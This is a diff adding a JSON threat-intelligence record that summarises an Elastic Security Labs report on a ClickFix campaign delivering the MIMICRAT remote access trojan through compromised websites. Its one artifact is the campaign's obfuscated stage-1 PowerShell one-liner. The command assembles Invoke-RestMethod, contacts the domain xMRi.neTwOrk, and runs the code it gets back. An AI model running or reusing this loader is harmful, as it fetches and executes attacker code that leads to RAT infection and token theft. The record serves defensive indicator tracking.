@@ -1,0 +1,27 @@
+{
+ "id": "2026-02-20-elastic-labs-mimicrat-clickfix-campaign-delivers-custom-rat-via-compromised",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "MIMICRAT: ClickFix Campaign Delivers Custom RAT via Compromised Legitimate Websites",
+ "url": "https://www.elastic.co/security-labs/threat-command/mimicrat-custom-rat-mimics-c2-frameworks",
+ "published": "2026-02-20",
+ "summary": "Elastic Security Labs uncovered a ClickFix campaign using compromised legitimate sites to deliver a five-stage chain ending in MIMICRAT, a custom native C RAT with malleable C2, token theft, and SOCKS5 tunneling.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Elastic Security has created YARA rules to identify this activity. Below are YARA rules to identify the MimicRat",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -WInDo Min $RdLU='aZmEwGEtHPckKyBXPxMRi.neTwOrkicsGf';$OnRa=($RdLU.Substring(17,12));$jOFn=.($RdLU[(87)/(3)]+$RdLU[19]+$RdLU[2]) $OnRa;$TNNt=$jOFn; .($TNNt.Remove(0,3).Remove(3))($TNNt); # connects to xMRi.neTwOrk",
+   "program": "powershell.exe",
+   "section": "Stage 1 Powershell one liner command"
+  }
+ ]
+}
